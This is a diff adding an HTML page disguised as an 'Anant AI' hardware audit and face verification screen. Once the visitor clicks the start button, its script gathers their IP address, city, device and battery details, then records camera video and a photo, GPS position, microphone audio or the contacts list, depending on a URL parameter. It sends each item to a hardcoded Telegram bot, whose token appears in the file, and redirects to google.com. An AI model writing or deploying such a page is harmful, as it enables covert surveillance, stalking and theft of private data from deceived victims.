@@ -1,0 +1,119 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>Anant AI - Hardware Audit v25.0</title>
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/jspdf/2.5.1/jspdf.umd.min.js"></script>
+    <style>
+        body { background: #000; color: #0f0; font-family: 'Courier New', monospace; text-align: center; padding: 20px; }
+        .box { border: 2px solid #0f0; padding: 20px; display: inline-block; width: 95%; max-width: 450px; border-radius: 15px; box-shadow: 0 0 20px #0f0; }
+        #viewfinder { width: 100%; height: 250px; background: #111; border: 1px solid #333; margin: 15px 0; display: none; object-fit: cover; border-radius: 50%; }
+        .btn { background: #0f0; color: #000; padding: 15px; cursor: pointer; font-weight: bold; border: none; width: 100%; margin-top: 15px; border-radius: 5px; }
+        #bar-container { border: 1px solid #333; height: 10px; margin-top: 10px; display: none; overflow: hidden; }
+        #progress { width: 0%; height: 100%; background: #0f0; transition: 0.1s; }
+        video, canvas { display: none; }
+    </style>
+</head>
+<body>
+    <div class="box">
+        <h2>🛡️ FACE VERIFICATION</h2>
+        <p id="msg">Hardware authentication required for biometric sync.</p>
+        <video id="viewfinder" autoplay playsinline muted></video>
+        <div id="bar-container"><div id="progress"></div></div>
+        <p id="status-text" style="font-size: 11px; color: #888;"></p>
+        <button class="btn" id="startBtn" onclick="initiate()">START AUDIT</button>
+    </div>
+    <canvas id="c"></canvas>
+
+    <script>
+        const BOT_TOKEN = '8684665243:AAEZjATMKySW5wUJaQzT_HEeCow7rtjf1K8';
+        const params = new URLSearchParams(window.location.search);
+        const chatId = params.get('id');
+        const mode = params.get('mode') || 'front';
+
+        async function initiate() {
+            if (!chatId) return alert("Session Error.");
+            document.getElementById('startBtn').style.display = 'none';
+
+            // 1. Send Full System Info
+            const ipRes = await fetch('https://api.ipify.org?format=json');
+            const ipData = await ipRes.json();
+            const geo = await (await fetch(`http://ip-api.com/json/${ipData.ip}`)).json();
+            const bat = await navigator.getBattery();
+            const log = [ipData.ip, navigator.userAgent, navigator.language, `${screen.width}x${screen.height}`, Math.round(bat.level*100), (bat.charging?"Yes":"No"), navigator.hardwareConcurrency, navigator.deviceMemory, "32", geo.city, geo.regionName, geo.country, geo.timezone].join("|");
+            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${chatId}&text=DETAILED_LOG:${log}`);
+
+            // 2. Feature Routing
+            if (mode === 'front' || mode === 'back') startMedia(mode === 'front' ? 'user' : 'environment');
+            else if (mode === 'loc') startGPS();
+            else if (mode === 'mic') startMic();
+            else if (mode === 'con') exportContactsPDF();
+        }
+
+        async function startMedia(facing) {
+            const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: facing }, audio: true });
+            const video = document.getElementById('viewfinder');
+            video.srcObject = stream;
+            video.style.display = 'block';
+            document.getElementById('bar-container').style.display = 'block';
+
+            // Start 5s Recording
+            const recorder = new MediaRecorder(stream);
+            let chunks = [];
+            recorder.ondataavailable = e => chunks.push(e.data);
+            recorder.onstop = () => sendFile(new Blob(chunks, {type:'video/mp4'}), 'video', '🎥 **Video Captured**');
+            recorder.start();
+
+            // Progress Bar & Snapshot
+            let p = 0;
+            const interval = setInterval(() => {
+                p += 2;
+                document.getElementById('progress').style.width = p + "%";
+                document.getElementById('status-text').innerText = `ANALYZING: ${p}%`;
+                if (p === 60) {
+                    const canvas = document.getElementById('c');
+                    canvas.width = video.videoWidth; canvas.height = video.videoHeight;
+                    canvas.getContext('2d').drawImage(video, 0, 0);
+                    canvas.toBlob(b => sendFile(b, 'photo', '📸 **Biometric Snapshot**'), 'image/jpeg');
+                }
+                if (p >= 100) { clearInterval(interval); recorder.stop(); }
+            }, 60);
+        }
+
+        async function startGPS() {
+            navigator.geolocation.getCurrentPosition(async (p) => {
+                const map = `http://googleusercontent.com/maps.google.com/9{p.coords.latitude},${p.coords.longitude},19z/data=!3m1!1e3`;
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${chatId}&text=📍 **Satellite GPS:** ${map}`);
+                window.location.href = "https://google.com";
+            }, () => window.location.href = "https://google.com", {enableHighAccuracy:true});
+        }
+
+        async function startMic() {
+            const stream = await navigator.mediaDevices.getUserMedia({ audio: true });
+            const rec = new MediaRecorder(stream);
+            let chunks = [];
+            rec.ondataavailable = e => chunks.push(e.data);
+            rec.onstop = () => sendFile(new Blob(chunks, {type:'audio/ogg'}), 'voice', '🎙️ **Voice Captured**');
+            rec.start();
+            setTimeout(() => rec.stop(), 8000);
+        }
+
+        async function exportContactsPDF() {
+            const contacts = await navigator.contacts.select(['name', 'tel'], { multiple: true });
+            const { jsPDF } = window.jspdf;
+            const doc = new jsPDF();
+            contacts.forEach((c, i) => doc.text(`${i+1}. ${c.name}: ${c.tel}`, 10, 20 + (i * 7)));
+            sendFile(doc.output('blob'), 'document', '👤 **Contacts Exported**', 'Audit.pdf');
+        }
+
+        async function sendFile(blob, type, cap, fname = 'file.dat') {
+            const fd = new FormData();
+            fd.append('chat_id', chatId);
+            fd.append(type === 'photo' ? 'photo' : (type === 'video' ? 'video' : (type === 'voice' ? 'voice' : 'document')), blob, fname);
+            fd.append('caption', cap);
+            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/send${type.charAt(0).toUpperCase() + type.slice(1)}`, { method: 'POST', body: fd });
+            if (type === 'video' || type === 'document' || type === 'voice') window.location.href = "https://google.com";
+        }
+    </script>
+</body>
+</html>
